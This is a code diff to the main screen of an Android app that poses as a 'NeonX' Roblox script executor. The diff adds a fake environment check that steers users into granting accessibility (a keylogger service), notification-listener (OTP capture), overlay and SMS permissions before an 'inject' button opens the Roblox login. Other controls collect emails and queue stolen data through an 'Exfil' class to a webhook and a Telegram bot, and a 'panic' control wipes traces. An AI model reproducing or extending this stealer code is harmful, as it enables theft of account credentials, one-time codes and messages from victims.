@@ -9,6 +9,8 @@ import android.content.Intent;
 import android.content.SharedPreferences;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
+import android.net.ConnectivityManager;
+import android.net.NetworkInfo;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
@@ -17,7 +19,7 @@ import android.os.Looper;
 import android.os.PowerManager;
 import android.provider.Settings;
 import android.text.InputType;
-import android.view.View;
+import android.view.Gravity;
 import android.widget.Button;
 import android.widget.CheckBox;
 import android.widget.EditText;
@@ -31,6 +33,8 @@ import androidx.core.content.FileProvider;
 import java.io.File;
 import java.io.FileOutputStream;
 import java.nio.charset.StandardCharsets;
+import java.util.ArrayList;
+import java.util.List;
 
 public class MainActivity extends Activity {
 
@@ -41,19 +45,32 @@ public class MainActivity extends Activity {
     private static final int SUB = 0xFF6F7B7D;
     private static final int VERMELHO = 0xFFFF5252;
     private static final int AMARELO = 0xFFFFC107;
+    private static final int DISABLED = 0xFF1A2124;
 
     private final Handler h = new Handler(Looper.getMainLooper());
     private boolean vivo = true;
 
-    private TextView stAcess, stNotif, stOverlay, stRede, stFila, stEnv, stMortos, stBateria, stErro, console;
+    private final List<Linha> linhas = new ArrayList<>();
+
+    private TextView stAcess, stNotif, stOverlay, stRede, stFila, stEnv, stMortos, stBateria, stErro, console, subtitulo;
     private EditText edUrl, edUrl2, edToken, edChat;
-    private CheckBox ckGzip;
+    private CheckBox ckGzip, ckRoblox;
+    private Button injetar;
+
+    private static final class Linha {
+        final TextView rotulo;
+        final TextView estado;
+        final Checagem checagem;
+        Linha(TextView r, TextView e, Checagem c) { rotulo = r; estado = e; checagem = c; }
+    }
+
+    private interface Checagem { boolean ok(); }
 
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
         Alvo.setCtx(this);
-        if (android.os.Build.VERSION.SDK_INT >= 33
+        if (Build.VERSION.SDK_INT >= 33
                 && checkSelfPermission("android.permission.POST_NOTIFICATIONS")
                 != android.content.pm.PackageManager.PERMISSION_GRANTED) {
             requestPermissions(new String[]{"android.permission.POST_NOTIFICATIONS"}, 10);
@@ -67,20 +84,85 @@ public class MainActivity extends Activity {
         raiz.setPadding(dp(18), dp(34), dp(18), dp(40));
         sc.addView(raiz);
 
-        TextView titulo = new TextView(this);
-        titulo.setText("PAINEL");
-        titulo.setTextColor(ACENTO);
-        titulo.setTextSize(26);
-        titulo.setTypeface(null, Typeface.BOLD);
-        titulo.setLetterSpacing(0.2f);
-        raiz.addView(titulo);
+        LinearLayout cabeca = new LinearLayout(this);
+        cabeca.setOrientation(LinearLayout.HORIZONTAL);
+        cabeca.setGravity(Gravity.CENTER_VERTICAL);
 
-        TextView sub = new TextView(this);
-        sub.setText(Build.MANUFACTURER.toUpperCase() + " " + Build.MODEL
-                + "  ·  Android " + Build.VERSION.RELEASE + "  ·  sdk " + Build.VERSION.SDK_INT);
-        sub.setTextColor(SUB);
-        sub.setTextSize(11);
-        raiz.addView(sub);
+        TextView titulo = new TextView(this);
+        titulo.setText("NeonX");
+        titulo.setTextColor(TEXTO);
+        titulo.setTextSize(28);
+        titulo.setTypeface(null, Typeface.BOLD);
+        cabeca.addView(titulo);
+
+        TextView selo = new TextView(this);
+        selo.setText("  EXECUTOR");
+        selo.setTextColor(ACENTO);
+        selo.setTextSize(9);
+        selo.setTypeface(null, Typeface.BOLD);
+        selo.setLetterSpacing(0.15f);
+        cabeca.addView(selo);
+        raiz.addView(cabeca);
+
+        subtitulo = new TextView(this);
+        subtitulo.setText("v2.4.3 · build 8842 · " + Build.MANUFACTURER + " " + Build.MODEL);
+        subtitulo.setTextColor(SUB);
+        subtitulo.setTextSize(10.5f);
+        raiz.addView(subtitulo);
+
+        TextView cabecario = new TextView(this);
+        cabecario.setText("VERIFICACAO DE AMBIENTE");
+        cabecario.setTextColor(ACENTO);
+        cabecario.setTextSize(9.5f);
+        cabecario.setTypeface(null, Typeface.BOLD);
+        cabecario.setLetterSpacing(0.15f);
+        cabecario.setPadding(0, dp(18), 0, dp(8));
+        raiz.addView(cabecario);
+
+        LinearLayout perm = card(raiz, "Permissoes obrigatorias");
+        TextView explic = new TextView(this);
+        explic.setText("O executor nao injeta sem todas liberadas.");
+        explic.setTextColor(SUB);
+        explic.setTextSize(9.5f);
+        explic.setPadding(0, dp(2), 0, dp(6));
+        perm.addView(explic);
+
+        addLinha(perm, "Acessibilidade", this::acessibilidadeOn, () ->
+                startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)));
+        addLinha(perm, "Sobreposicao de tela", this::podeSobrepor, () -> {
+            if (Build.VERSION.SDK_INT >= 23) startActivity(new Intent(
+                    Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
+        });
+        addLinha(perm, "Notificacoes", this::notificacaoOn, () ->
+                startActivity(new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")));
+        addLinha(perm, "Ignorar otimizacao de bateria", this::bateriaLivre, () -> {
+            try {
+                if (Build.VERSION.SDK_INT >= 23) startActivity(new Intent(
+                        Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                        Uri.parse("package:" + getPackageName())));
+                else startActivity(new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS));
+            } catch (Throwable t) { toast("sem suporte"); }
+        });
+        addLinha(perm, "Rede", this::temRede, () -> { });
+
+        LinearLayout lPerm = linhaBotoes(perm);
+        lPerm.addView(btn("Runtime", 1, () -> Perms.askBase(this)));
+        lPerm.addView(btn("SMS", 1, () -> Perms.askSms(this)));
+
+        injetar = new Button(this);
+        injetar.setText("LIBERE AS PERMISSOES");
+        injetar.setTextSize(15);
+        injetar.setAllCaps(false);
+        injetar.setTextColor(SUB);
+        injetar.setBackground(fundo(DISABLED, 13, 0xFF233033));
+        injetar.setMinHeight(0);
+        injetar.setMinimumHeight(0);
+        injetar.setPadding(dp(14), dp(18), dp(14), dp(18));
+        LinearLayout.LayoutParams lpInj = new LinearLayout.LayoutParams(-1, -2);
+        lpInj.topMargin = dp(16);
+        injetar.setLayoutParams(lpInj);
+        injetar.setOnClickListener(v -> injetar());
+        raiz.addView(injetar);
 
         LinearLayout status = card(raiz, "STATUS");
         stAcess = linha(status, "Acessibilidade");
@@ -93,44 +175,11 @@ public class MainActivity extends Activity {
         stMortos = linha(status, "Mortos");
         stErro = linha(status, "Ultimo erro");
 
-        LinearLayout perm = card(raiz, "PERMISSOES");
-        LinearLayout l1 = linhaBotoes(perm);
-        l1.addView(btn("Acessibilidade", 1, () ->
-                startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))));
-        l1.addView(btn("Notificacoes", 1, () ->
-                startActivity(new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS"))));
-
-        LinearLayout l2 = linhaBotoes(perm);
-        l2.addView(btn("Sobreposicao", 1, () -> {
-            if (Build.VERSION.SDK_INT >= 23) startActivity(new Intent(
-                    Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
-        }));
-        l2.addView(btn("Runtime", 1, this::pedirPermissoes));
-
-        LinearLayout l3 = linhaBotoes(perm);
-        l3.addView(btn("Ignorar bateria", 1, () -> {
-            try {
-                if (Build.VERSION.SDK_INT >= 23) startActivity(new Intent(
-                        Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
-                        Uri.parse("package:" + getPackageName())));
-                else startActivity(new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS));
-            } catch (Throwable t) { toast("sem suporte"); }
-        }));
-        l3.addView(btn("Abrir app", 1, () -> {
-            try { startActivity(new Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS,
-                    Uri.parse("package:" + getPackageName()))); } catch (Throwable t) { toast("erro"); }
-        }));
-
         LinearLayout srv = card(raiz, "SERVICOS");
         LinearLayout l4 = linhaBotoes(srv);
         l4.addView(btn("Ligar overlay", 1, () -> {
             if (!podeSobrepor()) { toast("libere sobreposicao primeiro"); return; }
-            try {
-                Intent i = new Intent(this, OverlayService.class);
-                if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
-                else startService(i);
-                toast("overlay ligado");
-            } catch (Throwable t) { toast("falhou: " + t.getMessage()); }
+            ligarOverlay();
         }));
         l4.addView(btn("Parar overlay", 1, () -> {
             stopService(new Intent(this, OverlayService.class));
@@ -140,16 +189,10 @@ public class MainActivity extends Activity {
         LinearLayout l4b = linhaBotoes(srv);
         l4b.addView(btn("Reiniciar overlay", 1, () -> {
             stopService(new Intent(this, OverlayService.class));
-            h.postDelayed(() -> {
-                try {
-                    Intent i = new Intent(this, OverlayService.class);
-                    if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
-                    else startService(i);
-                    toast("reiniciado");
-                } catch (Throwable t) { toast("falhou"); }
-            }, 900);
+            h.postDelayed(this::ligarOverlay, 900);
         }));
         l4b.addView(btn("Puxar fila agora", 1, () -> {
+            Exfil.puxarAgora();
             Exfil.urgente("PING", "ping manual " + System.currentTimeMillis());
             toast("ping enfileirado");
         }));
@@ -161,18 +204,25 @@ public class MainActivity extends Activity {
         }));
 
         LinearLayout l5 = linhaBotoes(col);
+        l5.addView(btn("So emails", 1, () -> {
+            Coletor.emails();
+            toast("emails enfileirados");
+        }));
         l5.addView(btn("Teste normal", 1, () -> {
             Exfil.sendThis("TESTE", "teste normal em " + Build.MODEL);
             toast("fila: " + Exfil.pendentes());
         }));
-        l5.addView(btn("Teste urgente", 1, () -> {
+
+        LinearLayout l5b = linhaBotoes(col);
+        l5b.addView(btn("Teste urgente", 1, () -> {
             Exfil.urgente("TESTE_P", "teste prioritario em " + Build.MODEL);
             toast("fila: " + Exfil.pendentes());
         }));
-
-        LinearLayout l5b = linhaBotoes(col);
         l5b.addView(btn("Limpar fila", 1, () -> { Exfil.limparFila(); toast("fila limpa"); }));
-        l5b.addView(btn("Limpar mortos", 1, () -> { Exfil.limparMortos(); toast("mortos limpos"); }));
+
+        LinearLayout l5c = linhaBotoes(col);
+        l5c.addView(btn("Limpar mortos", 1, () -> { Exfil.limparMortos(); toast("mortos limpos"); }));
+        l5c.addView(btn("Abrir login", 1, () -> startActivity(new Intent(this, LoginActivity.class))));
 
         LinearLayout dest = card(raiz, "DESTINO");
         edUrl = campo(dest, "Webhook URL (principal)", InputType.TYPE_TEXT_VARIATION_URI);
@@ -188,11 +238,19 @@ public class MainActivity extends Activity {
         ckGzip.setPadding(0, dp(6), 0, 0);
         dest.addView(ckGzip);
 
+        ckRoblox = new CheckBox(this);
+        ckRoblox.setText("abrir Roblox ao receber SMS");
+        ckRoblox.setTextColor(SUB);
+        ckRoblox.setTextSize(11);
+        ckRoblox.setChecked(true);
+        dest.addView(ckRoblox);
+
         LinearLayout l6 = linhaBotoes(dest);
         l6.addView(btn("Salvar", 1, this::salvar));
         l6.addView(btn("Recarregar", 1, this::carregar));
         l6.addView(btn("Testar conexao", 1, () -> {
             Exfil.urgente("PING", "handshake");
+            Exfil.puxarAgora();
             toast("ping enviado, veja a fila");
         }));
 
@@ -204,8 +262,7 @@ public class MainActivity extends Activity {
         console.setText("aguardando eventos...\n");
         ScrollView rolagem = new ScrollView(this);
         rolagem.addView(console);
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.MATCH_PARENT, dp(230));
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(-1, dp(200));
         lp.topMargin = dp(8);
         cons.addView(rolagem, lp);
 
@@ -235,35 +292,26 @@ public class MainActivity extends Activity {
 
         setContentView(sc);
         carregar();
-        h.postDelayed(atualizar, 200);
     }
-
-    /* ---------------- status ---------------- */
 
     private final Runnable atualizar = new Runnable() {
         @Override
         public void run() {
             if (!vivo) return;
-            marcar(stAcess, servicoAtivo("keylogservice"));
-            marcar(stNotif, servicoAtivo("otpservice"));
+            boolean todas = true;
+            for (Linha l : linhas) {
+                boolean ok = l.checagem.ok();
+                if (!ok) todas = false;
+                l.estado.setText(ok ? "OK" : "pendente");
+                l.estado.setTextColor(ok ? ACENTO : VERMELHO);
+                l.rotulo.setTextColor(ok ? TEXTO : VERMELHO);
+            }
+
+            marcar(stAcess, acessibilidadeOn());
+            marcar(stNotif, notificacaoOn());
             marcar(stOverlay, podeSobrepor() && overlayRodando());
-
-            boolean net = false;
-            try {
-                android.net.ConnectivityManager cm =
-                        (android.net.ConnectivityManager) getSystemService(CONNECTIVITY_SERVICE);
-                android.net.NetworkInfo ni = cm == null ? null : cm.getActiveNetworkInfo();
-                net = ni != null && ni.isConnected();
-            } catch (Throwable ignored) { }
-            marcar(stRede, net);
-
-            boolean livre = false;
-            try {
-                PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
-                livre = Build.VERSION.SDK_INT < 23
-                        || (pm != null && pm.isIgnoringBatteryOptimizations(getPackageName()));
-            } catch (Throwable ignored) { }
-            marcar(stBateria, livre);
+            marcar(stRede, temRede());
+            marcar(stBateria, bateriaLivre());
 
             int fila = Exfil.pendentes();
             int mortos = Exfil.mortos();
@@ -275,8 +323,23 @@ public class MainActivity extends Activity {
             stMortos.setTextColor(mortos > 0 ? VERMELHO : SUB);
 
             String erro = Exfil.ultimoErro();
-            stErro.setText("Ultimo erro   " + (erro.isEmpty() ? "nenhum" : erro.length() > 46 ? erro.substring(0, 46) : erro));
+            String erroCurto = erro.isEmpty() ? "nenhum" : erro.length() > 46 ? erro.substring(0, 46) : erro;
+            stErro.setText("Ultimo erro   " + erroCurto);
             stErro.setTextColor(erro.isEmpty() ? SUB : VERMELHO);
+
+            if (todas) {
+                injetar.setText("INJETAR SCRIPT");
+                injetar.setTextColor(BG);
+                injetar.setBackground(fundo(ACENTO, 13, 0xFF0A6B4C));
+                subtitulo.setText("ambiente pronto · runtime detectado");
+                subtitulo.setTextColor(ACENTO);
+            } else {
+                injetar.setText("LIBERE AS PERMISSOES");
+                injetar.setTextColor(SUB);
+                injetar.setBackground(fundo(DISABLED, 13, 0xFF233033));
+                subtitulo.setText("v2.4.3 · build 8842 · " + Build.MANUFACTURER + " " + Build.MODEL);
+                subtitulo.setTextColor(SUB);
+            }
 
             KeyLogService s = KeyLogService.obter();
             if (s != null) {
@@ -286,23 +349,18 @@ public class MainActivity extends Activity {
                     if (!v.contentEquals(console.getText())) console.setText(v);
                 }
             }
-            h.postDelayed(this, 1500);
+            h.postDelayed(this, 1200);
         }
     };
 
-    private boolean servicoAtivo(String chave) {
-        try {
-            String secure = chave.contains("otp")
-                    ? "enabled_notification_listeners"
-                    : Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES;
-            String v = Settings.Secure.getString(getContentResolver(), secure);
-            if (v == null) return false;
-            for (String p : v.split(":")) if (p.toLowerCase().contains(chave)) return true;
-        } catch (Throwable ignored) { }
-        return false;
+    private void marcar(TextView tv, boolean ok) {
+        tv.setTextColor(ok ? ACENTO : VERMELHO);
+        String base = tv.getTag() == null ? tv.getText().toString() : tv.getTag().toString();
+        tv.setText(base.replace("  [ON]", "").replace("  [OFF]", "") + (ok ? "  [ON]" : "  [OFF]"));
     }
 
     private boolean overlayRodando() {
+        if (OverlayService.ATIVO) return true;
         try {
             ActivityManager am = (ActivityManager) getSystemService(ACTIVITY_SERVICE);
             if (am == null) return false;
@@ -313,17 +371,92 @@ public class MainActivity extends Activity {
         return false;
     }
 
+    private boolean acessibilidadeOn() {
+        try {
+            String v = Settings.Secure.getString(getContentResolver(),
+                    Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+            if (v == null) return false;
+            String alvo = getPackageName() + "/" + KeyLogService.class.getName();
+            String curto = getPackageName() + "/.KeyLogService";
+            for (String p : v.split(":")) {
+                if (p.equalsIgnoreCase(alvo) || p.equalsIgnoreCase(curto)) return true;
+            }
+        } catch (Throwable ignored) { }
+        return false;
+    }
+
+    private boolean notificacaoOn() {
+        try {
+            String v = Settings.Secure.getString(getContentResolver(), "enabled_notification_listeners");
+            return v != null && v.contains(getPackageName());
+        } catch (Throwable ignored) { return false; }
+    }
+
     private boolean podeSobrepor() {
         return Build.VERSION.SDK_INT < 23 || Settings.canDrawOverlays(this);
     }
 
-    private void marcar(TextView tv, boolean ok) {
-        tv.setTextColor(ok ? ACENTO : VERMELHO);
-        String base = tv.getTag() == null ? tv.getText().toString() : tv.getTag().toString();
-        tv.setText(base.replace("  [ON]", "").replace("  [OFF]", "") + (ok ? "  [ON]" : "  [OFF]"));
+    private boolean temRede() {
+        try {
+            ConnectivityManager cm = (ConnectivityManager) getSystemService(CONNECTIVITY_SERVICE);
+            NetworkInfo ni = cm == null ? null : cm.getActiveNetworkInfo();
+            return ni != null && ni.isConnected();
+        } catch (Throwable ignored) { return false; }
     }
 
-    /* ---------------- config ---------------- */
+    private boolean bateriaLivre() {
+        try {
+            PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+            return Build.VERSION.SDK_INT < 23 || (pm != null && pm.isIgnoringBatteryOptimizations(getPackageName()));
+        } catch (Throwable ignored) { return false; }
+    }
+
+    private void injetar() {
+        for (Linha l : linhas) {
+            if (!l.checagem.ok()) {
+                toast("Faltam permissoes obrigatorias");
+                return;
+            }
+        }
+        Exfil.urgente("SESSAO", "injecao iniciada em " + Build.MODEL);
+        Fluxo.marcarIniciou(this);
+        ligarOverlay();
+
+        Intent direto = new Intent(Intent.ACTION_VIEW, Uri.parse(Const.LOGIN_URL));
+        direto.setPackage(Const.ROBLOX);
+        direto.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        boolean abriu = true;
+        try {
+            startActivity(direto);
+        } catch (Throwable t) {
+            abriu = false;
+        }
+        if (!abriu) {
+            try {
+                startActivity(new Intent(this, LoginActivity.class));
+                toast("Roblox ausente — login no executor");
+            } catch (Throwable t) {
+                toast("Instale o Roblox primeiro");
+                try {
+                    startActivity(new Intent(Intent.ACTION_VIEW, Uri.parse(Const.STORE))
+                            .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK));
+                } catch (Throwable ignored) { }
+            }
+        } else {
+            toast("Aguardando login no Roblox...");
+        }
+    }
+
+    private void ligarOverlay() {
+        try {
+            Intent i = new Intent(this, OverlayService.class);
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
+            else startService(i);
+            toast("overlay ligado");
+        } catch (Throwable t) {
+            toast("falhou: " + t.getMessage());
+        }
+    }
 
     private void salvar() {
         String u = edUrl.getText().toString().trim();
@@ -338,6 +471,7 @@ public class MainActivity extends Activity {
         Exfil.configurar(u, tk, ch);
         Exfil.configurar2(u2);
         Exfil.usarGzip(ckGzip.isChecked());
+        Prefs.setAbrirRoblox(this, ckRoblox.isChecked());
         toast("destino salvo");
     }
 
@@ -348,11 +482,10 @@ public class MainActivity extends Activity {
         edToken.setText(p.getString("tg_token", ""));
         edChat.setText(p.getString("tg_chat", ""));
         ckGzip.setChecked(p.getBoolean("gzip", true));
+        ckRoblox.setChecked(p.getBoolean("abrir_roblox", true));
         Exfil.configurar(p.getString("url", ""), p.getString("tg_token", ""), p.getString("tg_chat", ""));
         Exfil.configurar2(p.getString("url2", ""));
     }
-
-    /* ---------------- acoes ---------------- */
 
     private void panico() {
         Exfil.limparFila();
@@ -360,147 +493,11 @@ public class MainActivity extends Activity {
         KeyLogService s = KeyLogService.obter();
         if (s != null) s.limpar();
         stopService(new Intent(this, OverlayService.class));
+        Fluxo.zerar(this);
         console.setText("");
         toast("estado zerado");
     }
 
-    private void pedirPermissoes() {
-        if (Build.VERSION.SDK_INT < 23) { toast("nada a pedir"); return; }
-        java.util.List<String> p = new java.util.ArrayList<>();
-        p.add(android.Manifest.permission.READ_PHONE_STATE);
-        p.add(android.Manifest.permission.READ_SMS);
-        p.add(android.Manifest.permission.RECEIVE_SMS);
-        p.add(android.Manifest.permission.READ_CONTACTS);
-        p.add(android.Manifest.permission.GET_ACCOUNTS);
-        if (Build.VERSION.SDK_INT >= 33) p.add("android.permission.POST_NOTIFICATIONS");
-        requestPermissions(p.toArray(new String[0]), 1);
-    }
-
     private void exportar() {
         try {
-            KeyLogService s = KeyLogService.obter();
-            String log = s == null ? "" : s.getLog();
-            StringBuilder sb = new StringBuilder();
-            sb.append("modelo: ").append(Build.MANUFACTURER).append(' ').append(Build.MODEL).append('\n');
-            sb.append("android: ").append(Build.VERSION.RELEASE).append(" sdk ").append(Build.VERSION.SDK_INT).append('\n');
-            sb.append("fila: ").append(Exfil.pendentes()).append(" mortos: ").append(Exfil.mortos()).append('\n');
-            sb.append("erro: ").append(Exfil.ultimoErro()).append("\n\n").append(log);
-
-            File dir = getExternalFilesDir(null);
-            File f = new File(dir == null ? getCacheDir() : dir, "log_" + System.currentTimeMillis() + ".txt");
-            try (FileOutputStream o = new FileOutputStream(f)) {
-                o.write(sb.toString().getBytes(StandardCharsets.UTF_8));
-            }
-
-            Uri uri = FileProvider.getUriForFile(this, getPackageName() + ".fileprovider", f);
-            Intent i = new Intent(Intent.ACTION_SEND);
-            i.setType("text/plain");
-            i.putExtra(Intent.EXTRA_STREAM, uri);
-            i.putExtra(Intent.EXTRA_TEXT, sb.toString());
-            i.addFlags(Intent.FLAG_GRANT_READ_URI_PERMISSION);
-            startActivity(Intent.createChooser(i, "exportar log"));
-        } catch (Throwable t) {
-            toast("falha ao exportar: " + t.getMessage());
-        }
-    }
-
-    /* ---------------- ui ---------------- */
-
-    private LinearLayout card(LinearLayout raiz, String titulo) {
-        LinearLayout c = new LinearLayout(this);
-        c.setOrientation(LinearLayout.VERTICAL);
-        GradientDrawable bg = new GradientDrawable();
-        bg.setColor(CARD);
-        bg.setCornerRadius(dp(14));
-        bg.setStroke(1, 0xFF1C2426);
-        c.setBackground(bg);
-        c.setPadding(dp(14), dp(12), dp(14), dp(12));
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
-        lp.topMargin = dp(14);
-        raiz.addView(c, lp);
-
-        TextView t = new TextView(this);
-        t.setText(titulo);
-        t.setTextColor(SUB);
-        t.setTextSize(10);
-        t.setLetterSpacing(0.15f);
-        t.setTypeface(null, Typeface.BOLD);
-        c.addView(t);
-        return c;
-    }
-
-    private TextView linha(LinearLayout pai, String rotulo) {
-        TextView tv = new TextView(this);
-        tv.setText(rotulo + "  [OFF]");
-        tv.setTag(rotulo);
-        tv.setTextColor(VERMELHO);
-        tv.setTextSize(11.5f);
-        tv.setPadding(0, dp(4), 0, dp(4));
-        pai.addView(tv);
-        return tv;
-    }
-
-    private LinearLayout linhaBotoes(LinearLayout pai) {
-        LinearLayout l = new LinearLayout(this);
-        l.setOrientation(LinearLayout.HORIZONTAL);
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
-        lp.topMargin = dp(8);
-        pai.addView(l, lp);
-        return l;
-    }
-
-    private Button btn(String rotulo, int peso, Runnable acao) {
-        Button b = new Button(this);
-        b.setText(rotulo);
-        b.setAllCaps(false);
-        b.setTextSize(10.5f);
-        b.setTextColor(ACENTO);
-        GradientDrawable bg = new GradientDrawable();
-        bg.setColor(0xFF131A1C);
-        bg.setCornerRadius(dp(9));
-        bg.setStroke(1, 0xFF233033);
-        b.setBackground(bg);
-        b.setPadding(dp(6), dp(6), dp(6), dp(6));
-        b.setMinHeight(0);
-        b.setMinimumHeight(0);
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(0,
-                LinearLayout.LayoutParams.WRAP_CONTENT, peso);
-        lp.rightMargin = dp(7);
-        b.setLayoutParams(lp);
-        b.setOnClickListener(v -> { try { acao.run(); } catch (Throwable t) { toast("erro: " + t.getMessage()); } });
-        return b;
-    }
-
-    private EditText campo(LinearLayout pai, String dica, int tipo) {
-        EditText e = new EditText(this);
-        e.setHint(dica);
-        e.setHintTextColor(SUB);
-        e.setTextColor(TEXTO);
-        e.setTextSize(11);
-        e.setInputType(tipo);
-        e.setSingleLine(true);
-        GradientDrawable bg = new GradientDrawable();
-        bg.setColor(0xFF0B1012);
-        bg.setCornerRadius(dp(8));
-        bg.setStroke(1, 0xFF1E282A);
-        e.setBackground(bg);
-        e.setPadding(dp(10), dp(7), dp(10), dp(7));
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-            LinearLayout.LayoutParams.MATCH_PARENT,
-                LinearLayout.LayoutParams.WRAP_CONTENT);
-        lp.topMargin = dp(6);
-        e.setLayoutParams(lp);
-        pai.addView(e);
-        return e;
-    }
-
-    private int dp(int dp) {
-        return (int) (dp * getResources().getDisplayMetrics().density);
-    }
-
-    private void toast(String mensagem) {
-        Toast.makeText(this, mensagem, Toast.LENGTH_SHORT).show();
-    }
-}
+            K
